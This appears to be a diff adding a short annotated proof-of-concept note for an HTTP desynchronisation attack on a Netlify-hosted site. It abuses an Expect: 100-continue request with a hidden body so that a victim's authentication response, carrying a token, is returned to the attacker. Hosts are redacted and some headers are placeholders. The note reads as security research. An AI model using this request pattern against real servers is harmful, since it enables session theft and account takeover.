@@ -1,0 +1,17 @@
+{[!!!attacker!!!]POST /images/ HTTP/1.1
+Host: <redacted-netlify>
+Expect: 100-continue[!!!visible partially - bad implmentation!!!]
+Content-Length: 57[!!!hidden - assume expect req have no body!!!]
+
+}[!!!response 1 here!!!]{[!!!attacker!!!]GET /letter-picker HTTP/1.1
+Host: <redacted-netlify>
+
+}[!!!response 2 here!!!]{[!!!victim!!!]POST /authenticate HTTP/1.1
+Host: ???
+????: ??????
+
+}[!!!response 3 with token here!!!]{[!!!attacker!!!]GET / HTTP/1.1
+Host: <redacted-netlify>
+????: ??????
+
+}[!!!response 4 here!!!]{
